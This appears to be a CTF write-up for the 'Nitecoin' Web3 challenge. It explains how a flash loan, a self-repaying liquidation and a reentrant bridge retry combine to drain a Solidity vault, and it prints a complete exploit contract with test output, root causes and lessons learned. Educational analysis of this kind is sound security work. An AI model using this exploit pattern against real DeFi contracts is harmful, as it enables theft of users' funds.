@@ -1,0 +1,292 @@
+---
+title: "Nitecoin: Flash-Loan-to-Liquidate and Vault Reentrancy"
+description: "Draining a DeFi vault with a self-repaying flash loan and a reentrant collateral release."
+locale: en
+category: web
+competition: NiteCTF 2026
+difficulty: hard
+author: sakuya0x378
+publishedAt: 2026-12-14
+tags: [ethereum, defi, flashloan, reentrancy, web3]
+featured: false
+draft: false
+---
+
+## Introduction
+
+Nitecoin was a DeFi-themed Web3 challenge. The handout contained five
+contracts plus a `Setup` contract:
+
+- `NITE.sol` — a minimal ERC20-like token.
+- `Vault.sol` — holds collateral and releases it on behalf of the bridge.
+- `Bridge.sol` — coordinates collateral releases between the pool and vault.
+- `Pool.sol` — a lending pool with positions, liquidation, and flash loans.
+- `DEX.sol` — a fixed-rate NITE/ETH exchange.
+
+The success condition was simple:
+
+```solidity
+function isSolved() external view returns (bool) {
+    return address(vault).balance == 0;
+}
+```
+
+So the entire challenge reduced to draining the Vault.
+
+## Initial Analysis
+
+`Setup` was deployed with 20 ETH and distributed it as follows:
+
+- `5 ETH` to the `Vault` constructor.
+- `10 ETH` to the `DEX`.
+- `5 ETH` sent through `vault.lockCollateral{value: 5 ether}(BORROWER)`.
+
+That means the Vault actually held **10 ETH**, but only **5 ETH** was recorded
+in `locked[BORROWER]`. This mismatch was the first major clue.
+
+The initial state was:
+
+```text
+vault ETH balance:                 10 ETH
+vault.locked[BORROWER]:             5 ETH
+pool NITE liquidity:           50,000 NITE
+debt[BORROWER]:                10,000 NITE
+collateralAmount[BORROWER]:         5 ETH
+```
+
+The challenge therefore had two problems to solve:
+
+1. Get the 10,000 NITE needed to liquidate the seeded borrower.
+2. Drain the extra 5 ETH that was sitting in the Vault but was not backed by
+   `locked[BORROWER]`.
+
+## Investigation
+
+### `Vault.releaseCollateral`
+
+```solidity
+function releaseCollateral(address liquidator, address borrower, uint256 amount) external {
+    require(msg.sender == bridge, "vault: not bridge");
+    require(locked[borrower] >= amount, "vault: insufficient locked");
+
+    (bool ok,) = liquidator.call{value: amount}("");
+    require(ok, "vault: send failed");
+
+    unchecked {
+        locked[borrower] -= amount;
+    }
+}
+```
+
+This violates checks-effects-interactions: the ETH transfer happens **before**
+`locked[borrower]` is decremented. A reentrant call can therefore release the
+same collateral twice before the first decrement occurs.
+
+### `Bridge.sendCollateralRelease` / `retryDelivery`
+
+```solidity
+function sendCollateralRelease(address liquidator, address borrower, uint256 amount) external {
+    require(msg.sender == Pool, "bridge: not pool");
+    pendingLiquidator = liquidator;
+    pendingBorrower = borrower;
+    pendingAmount = amount;
+    _deliver();
+}
+
+function retryDelivery() external {
+    require(pendingLiquidator != address(0), "bridge: nothing pending");
+    _deliver();
+}
+```
+
+`retryDelivery()` is public, and the pending values are only cleared after
+`_deliver()` returns. During the Vault's ETH transfer, the pending values are
+still set, so the recipient can call `retryDelivery()` and trigger a second
+release.
+
+### Flash loan and liquidation
+
+```solidity
+function flashLoan(uint256 amount) external {
+    uint256 before = nite.balanceOf(address(this));
+    require(before >= amount, "pool: insufficient liquidity");
+
+    nite.transfer(msg.sender, amount);
+    IFlashLoanReceiver(msg.sender).onFlashLoan(amount);
+
+    require(
+        nite.balanceOf(address(this)) >= before,
+        "pool: flash loan not repaid"
+    );
+}
+```
+
+`flashLoan` calls the receiver before checking repayment, and it does not use
+the `_liquidating` guard. Inside the callback we can call `liquidate()`:
+
+```solidity
+function liquidate(address borrower) external {
+    require(!_liquidating, "pool: no reentrance");
+    _liquidating = true;
+
+    uint256 d = debt[borrower];
+    uint256 c = collateralAmount[borrower];
+    require(d > 0, "pool: no debt");
+
+    nite.transferFrom(msg.sender, address(this), d);
+    debt[borrower]             = 0;
+    collateralAmount[borrower] = 0;
+
+    bridge.sendCollateralRelease(msg.sender, borrower, c);
+
+    _liquidating = false;
+}
+```
+
+The borrowed NITE can be used to pay the debt in `liquidate()`. That transfer
+goes straight back into the pool, repaying the flash loan before the
+repayment check runs. No upfront capital is required.
+
+## Solution
+
+The exploit does three things:
+
+1. Flash-borrow exactly the borrower's debt.
+2. In the callback, approve the pool and liquidate the seeded borrower.
+3. During the Vault's ETH transfer, call `bridge.retryDelivery()` once to
+   release the collateral a second time.
+
+The full exploit contract:
+
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.20;
+
+interface INITE {
+    function approve(address spender, uint256 amount) external returns (bool);
+}
+
+interface IBridge {
+    function retryDelivery() external;
+}
+
+interface ILendingPool {
+    function flashLoan(uint256 amount) external;
+    function liquidate(address borrower) external;
+    function debt(address borrower) external view returns (uint256);
+}
+
+interface ISetup {
+    function nite() external view returns (address);
+    function bridge() external view returns (address);
+    function pool() external view returns (address);
+    function BORROWER() external view returns (address);
+    function DEBT() external view returns (uint256);
+    function isSolved() external view returns (bool);
+}
+
+contract Exploit {
+    ISetup public immutable setup;
+    ILendingPool public immutable pool;
+    INITE public immutable nite;
+    IBridge public immutable bridge;
+    address public immutable borrower;
+
+    bool private reentered;
+
+    constructor(address _setup) {
+        setup = ISetup(_setup);
+        pool = ILendingPool(setup.pool());
+        nite = INITE(setup.nite());
+        bridge = IBridge(setup.bridge());
+        borrower = setup.BORROWER();
+    }
+
+    function attack() external {
+        pool.flashLoan(pool.debt(borrower));
+    }
+
+    function onFlashLoan(uint256 amount) external {
+        require(msg.sender == address(pool), "only pool");
+        nite.approve(address(pool), amount);
+        pool.liquidate(borrower);
+    }
+
+    receive() external payable {
+        if (!reentered) {
+            reentered = true;
+            // Bridge.pending* is still set and Vault.locked[borrower]
+            // has not been decremented yet.
+            (bool success, ) = address(bridge).call(
+                abi.encodeWithSignature("retryDelivery()")
+            );
+            if (!success) {
+                // Vault was already empty (single-release case).
+            }
+        }
+    }
+}
+```
+
+A Foundry test against the handout confirmed the result:
+
+```text
+vault before: 10000000000000000000
+vault after : 0
+exploit ETH : 10000000000000000000
+isSolved    : true
+```
+
+On the live instance, the same exploit was deployed and `attack()` was called.
+Afterward:
+
+```text
+isSolved:      true
+vault balance: 0
+```
+
+## Root Cause
+
+Several issues combined:
+
+1. **Checks-effects-interactions violation in `Vault.releaseCollateral`.** The
+   external ETH transfer happens before `locked[borrower]` is decremented.
+2. **Reentrancy through the Bridge.** `Bridge.retryDelivery()` is public and
+   the pending release is not cleared until after the external call.
+3. **Flash-loan callback reentrancy.** `flashLoan()` calls an untrusted
+   receiver before validating repayment, and `liquidate()` can be called from
+   inside that callback.
+4. **Accounting mismatch.** The Vault held 5 ETH from its constructor that was
+   never recorded in `locked`, so a single legitimate release could never
+   empty it. The double release drains both the locked collateral and the
+   unaccounted constructor balance.
+5. **The `unchecked` block is load-bearing, not incidental.** After the second
+   (reentrant) release, `locked[borrower]` is already `0`; the *first*
+   release's own `unchecked { locked[borrower] -= amount; }` then runs
+   `0 - 5 ether`, which silently wraps instead of reverting. Without
+   `unchecked`, this exact double-release pattern would revert on arithmetic
+   underflow and the attack would fail — the wrapping arithmetic is what
+   lets both releases go through cleanly.
+
+## Lessons Learned
+
+- Follow checks-effects-interactions for every external value transfer.
+- Treat flash-loan callbacks as untrusted reentrancy entry points. Guard all
+  state-changing functions that share the same funds, not only the obvious
+  liquidation path.
+- Clear pending state before making an external call, or add a reentrancy
+  guard to the bridge delivery function.
+- Keep contract accounting explicit. Constructor `msg.value` that is not
+  tracked by the same accounting system is a red flag.
+- Be suspicious of `unchecked` blocks around balance/accounting decrements.
+  Solidity 0.8's default overflow/underflow reverts are a free safety net
+  against exactly this class of double-spend; opting out of them on a value
+  that an external call can influence removes the one thing that would have
+  turned this bug into a revert instead of a drain.
+
+## References
+
+- [Solidity docs: Reentrancy](https://docs.soliditylang.org/en/latest/security-considerations.html#re-entrancy)
+- [EIP-3156: Flash Loans](https://eips.ethereum.org/EIPS/eip-3156)
+- [Foundry Book](https://book.getfoundry.sh/)
+- [TCP1P CTF Blockchain Infrastructure](https://github.com/TCP1P/TCP1P-CTF-Blockchain-Infra)
